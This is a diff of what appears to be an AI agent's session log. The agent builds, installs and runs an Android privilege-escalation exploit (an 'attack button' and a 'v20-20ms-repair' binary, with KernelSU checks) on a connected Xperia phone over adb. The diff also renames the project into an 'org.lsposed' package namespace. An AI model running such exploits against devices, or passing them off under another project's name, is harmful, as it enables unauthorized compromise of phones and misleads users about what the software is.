@@ -5679,8 +5679,8 @@ V20 已部署前准备完成并提交为 `6214132`。手机 CE 仍未解锁；�
 > <details><summary>Edited a file, ran 2 commands</summary>
 >
 > - Wrote `./Makefile` (+6 -1)
-> - Ran `./gradlew :app:assembleDebug && apk=$(find app/build/outputs/apk/debug -maxdepth 1 -name '*.apk' -type f | head -1) && unzip -p "$apk" lib/arm64-v8a/libghostlock_v2.so | shasum -a 256 && unzip -l "$apk" | rg 'lib/arm64-v8a/libghostlock(_v[23])?\.so' && git diff --check && git status --short`
-> - Ran `cleanup_dir=$(mktemp -d /tmp/ghostlock-success-build.XXXXXX) && mv app/build "$cleanup_dir/app-build" && ./gradlew :app:assembleDebug && apk=$(find app/build/outputs/apk/debug -maxdepth 1 -name '*.apk' -type f | head -1) && unzip -p "$apk" lib/arm64-v8a/libghostlock_v2.so | shasum -a 256 && unzip -l "$apk" | rg 'lib/arm64-v8a/libghostlock(_v[23])?\.so' && git diff --check && git status --short`
+> - Ran `./gradlew :app:assembleDebug && apk=$(find app/build/outputs/apk/debug -maxdepth 1 -name '*.apk' -type f | head -1) && unzip -p "$apk" lib/arm64-v8a/liblsprivilege_v2.so | shasum -a 256 && unzip -l "$apk" | rg 'lib/arm64-v8a/liblsprivilege(_v[23])?\.so' && git diff --check && git status --short`
+> - Ran `cleanup_dir=$(mktemp -d /tmp/lsprivilege-success-build.XXXXXX) && mv app/build "$cleanup_dir/app-build" && ./gradlew :app:assembleDebug && apk=$(find app/build/outputs/apk/debug -maxdepth 1 -name '*.apk' -type f | head -1) && unzip -p "$apk" lib/arm64-v8a/liblsprivilege_v2.so | shasum -a 256 && unzip -l "$apk" | rg 'lib/arm64-v8a/liblsprivilege(_v[23])?\.so' && git diff --check && git status --short`
 >
 > </details>
 >
@@ -5688,7 +5688,7 @@ V20 已部署前准备完成并提交为 `6214132`。手机 CE 仍未解锁；�
 >
 > <details><summary>Ran a command</summary>
 >
-> - Ran `git add Makefile app/src/main/jniLibs/arm64-v8a/libghostlock_v2.so app/src/main/kotlin/com/ghostlock/app/ui/GhostlockUi.kt app/src/main/res/values/strings.xml app/src/main/res/values-zh/strings.xml && git commit -m 'Restore verified Xperia V20 attack button' && git status --short && git log --oneline -3`
+> - Ran `git add Makefile app/src/main/jniLibs/arm64-v8a/liblsprivilege_v2.so app/src/main/kotlin/org/lsposed/lsprivilege/ui/LSPrivilegeUi.kt app/src/main/res/values/strings.xml app/src/main/res/values-zh/strings.xml && git commit -m 'Restore verified Xperia V20 attack button' && git status --short && git log --oneline -3`
 >
 > </details>
 >
@@ -5700,7 +5700,7 @@ V20 已部署前准备完成并提交为 `6214132`。手机 CE 仍未解锁；�
 > apk=$(find app/build/outputs/apk/debug -maxdepth 1 -name '*.apk' -type f | head -1)
 > adb get-state
 > adb install -r "$apk"
-> adb shell 'am force-stop com.ghostlock.app; monkey -p com.ghostlock.app 1 >/dev/null; sleep 1; pm path com.ghostlock.app; pidof com.ghostlock.app; uname -r; run-as com.ghostlock.app ls -l files/ksud 2>/dev/null || true'`
+> adb shell 'am force-stop org.lsposed.lsprivilege; monkey -p org.lsposed.lsprivilege 1 >/dev/null; sleep 1; pm path org.lsposed.lsprivilege; pidof org.lsposed.lsprivilege; uname -r; run-as org.lsposed.lsprivilege ls -l files/ksud 2>/dev/null || true'`
 >
 > </details>
 >
@@ -5712,7 +5712,7 @@ V20 已部署前准备完成并提交为 `6214132`。手机 CE 仍未解锁；�
 > - Ran `set -e
 > apk=$(find app/build/outputs/apk/debug -maxdepth 1 -name '*.apk' -type f | head -1)
 > adb install -r "$apk"
-> adb shell 'am force-stop com.ghostlock.app; monkey -p com.ghostlock.app 1 >/dev/null; sleep 1; pm path com.ghostlock.app; pidof com.ghostlock.app; uname -r; run-as com.ghostlock.app ls -l files/ksud 2>/dev/null || true'`
+> adb shell 'am force-stop org.lsposed.lsprivilege; monkey -p org.lsposed.lsprivilege 1 >/dev/null; sleep 1; pm path org.lsposed.lsprivilege; pidof org.lsposed.lsprivilege; uname -r; run-as org.lsposed.lsprivilege ls -l files/ksud 2>/dev/null || true'`
 >
 > </details>
 </details>
@@ -5729,7 +5729,7 @@ V20 已部署前准备完成并提交为 `6214132`。手机 CE 仍未解锁；�
 未自动执行攻击。
 
 > 怎么又失败了，现在完全回滚
-> [@README.md](file:///Users/nickji/Documents/Program/Analysis/ghostlock-app/README.md)
+> [@README.md](file:///Users/nickji/Documents/Program/Analysis/lsprivilege-app/README.md)
 
 <details><summary>8 previous messages</summary>
 
@@ -5747,8 +5747,8 @@ V20 已部署前准备完成并提交为 `6214132`。手机 CE 仍未解锁；�
 >
 > - Ran `set -e
 > ndk_dir=$(awk -F= '/^ndk.dir=/{print substr($0,index($0,"=")+1)}' local.properties)
-> ANDROID_NDK_HOME="$ndk_dir" NDK_ROOT="$ndk_dir" make PREBUILT=darwin-x86_64 ghostlock
-> if [ -d app/build ]; then cleanup_dir=$(mktemp -d /tmp/ghostlock-full-rollback.XXXXXX); mv app/build "$cleanup_dir/app-build"; fi
+> ANDROID_NDK_HOME="$ndk_dir" NDK_ROOT="$ndk_dir" make PREBUILT=darwin-x86_64 lsprivilege
+> if [ -d app/build ]; then cleanup_dir=$(mktemp -d /tmp/lsprivilege-full-rollback.XXXXXX); mv app/build "$cleanup_dir/app-build"; fi
 > ./gradlew :app:assembleDebug`
 >
 > </details>
@@ -5760,17 +5760,17 @@ V20 已部署前准备完成并提交为 `6214132`。手机 CE 仍未解锁；�
 > - Ran `set -e
 > touch src/core/main.c
 > ndk_dir=$(awk -F= '/^ndk.dir=/{print substr($0,index($0,"=")+1)}' local.properties)
-> ANDROID_NDK_HOME="$ndk_dir" NDK_ROOT="$ndk_dir" make PREBUILT=darwin-x86_64 ghostlock
+> ANDROID_NDK_HOME="$ndk_dir" NDK_ROOT="$ndk_dir" make PREBUILT=darwin-x86_64 lsprivilege
 > ./gradlew :app:assembleDebug
-> shasum -a 256 ghostlock
+> shasum -a 256 lsprivilege
 > apk=$(find app/build/outputs/apk/debug -maxdepth 1 -name '*.apk' -type f | head -1)
-> unzip -p "$apk" lib/arm64-v8a/libghostlock.so | shasum -a 256
+> unzip -p "$apk" lib/arm64-v8a/liblsprivilege.so | shasum -a 256
 > git status --short --branch`
 > - Ran `set -e
 > apk=$(find app/build/outputs/apk/debug -maxdepth 1 -name '*.apk' -type f | head -1)
 > adb get-state
 > adb install -r "$apk"
-> adb shell 'am force-stop com.ghostlock.app; monkey -p com.ghostlock.app 1 >/dev/null; sleep 1; pm path com.ghostlock.app; pidof com.ghostlock.app; uname -r; run-as com.ghostlock.app ls -l files/ksud 2>/dev/null || true'`
+> adb shell 'am force-stop org.lsposed.lsprivilege; monkey -p org.lsposed.lsprivilege 1 >/dev/null; sleep 1; pm path org.lsposed.lsprivilege; pidof org.lsposed.lsprivilege; uname -r; run-as org.lsposed.lsprivilege ls -l files/ksud 2>/dev/null || true'`
 >
 > </details>
 >
@@ -5781,7 +5781,7 @@ V20 已部署前准备完成并提交为 `6214132`。手机 CE 仍未解锁；�
 > - Ran `set -e
 > apk=$(find app/build/outputs/apk/debug -maxdepth 1 -name '*.apk' -type f | head -1)
 > adb install -r -d "$apk"
-> adb shell 'am force-stop com.ghostlock.app; monkey -p com.ghostlock.app 1 >/dev/null; sleep 1; dumpsys package com.ghostlock.app | grep -m1 versionCode; pm path com.ghostlock.app; pidof com.ghostlock.app; run-as com.ghostlock.app ls -l files/ksud 2>/dev/null || true'`
+> adb shell 'am force-stop org.lsposed.lsprivilege; monkey -p org.lsposed.lsprivilege 1 >/dev/null; sleep 1; dumpsys package org.lsposed.lsprivilege | grep -m1 versionCode; pm path org.lsposed.lsprivilege; pidof org.lsposed.lsprivilege; run-as org.lsposed.lsprivilege ls -l files/ksud 2>/dev/null || true'`
 >
 > </details>
 </details>
@@ -5796,7 +5796,7 @@ V20 已部署前准备完成并提交为 `6214132`。手机 CE 仍未解锁；�
 - 未跟踪的 `README 2.md` 保持不动。
 
 > 远程执行一次
-> [@README.md](file:///Users/nickji/Documents/Program/Analysis/ghostlock-app/README.md)
+> [@README.md](file:///Users/nickji/Documents/Program/Analysis/lsprivilege-app/README.md)
 
 <details><summary>4 previous messages</summary>
 
@@ -5804,7 +5804,7 @@ V20 已部署前准备完成并提交为 `6214132`。手机 CE 仍未解锁；�
 >
 > <details><summary>Ran a command</summary>
 >
-> - Ran `adb get-state && adb shell 'echo boot=$(getprop sys.boot_completed) uptime=$(cat /proc/uptime); getenforce; grep -i "^kernelsu " /proc/modules 2>/dev/null || true; run-as com.ghostlock.app ls -l files/ghostlock-v20-20ms-repair files/ksud 2>&1'`
+> - Ran `adb get-state && adb shell 'echo boot=$(getprop sys.boot_completed) uptime=$(cat /proc/uptime); getenforce; grep -i "^kernelsu " /proc/modules 2>/dev/null || true; run-as org.lsposed.lsprivilege ls -l files/lsprivilege-v20-20ms-repair files/ksud 2>&1'`
 >
 > </details>
 >
@@ -5813,7 +5813,7 @@ V20 已部署前准备完成并提交为 `6214132`。手机 CE 仍未解锁；�
 > <details><summary>Ran 2 commands</summary>
 >
 > - Ran `adb get-state && adb shell 'echo boot=$(getprop sys.boot_completed) uptime=$(cut -d" " -f1 /proc/uptime); getenforce; su -c id; grep -i "^kernelsu " /proc/modules; service check activity; service check package'`
-> - Ran `adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 GHOSTLOCK_DISABLE_MODULES=1 ./ghostlock-v20-20ms-repair 2>&1'"`
+> - Ran `adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 LSPRIVILEGE_DISABLE_MODULES=1 ./lsprivilege-v20-20ms-repair 2>&1'"`
 >
 > </details>
 </details>
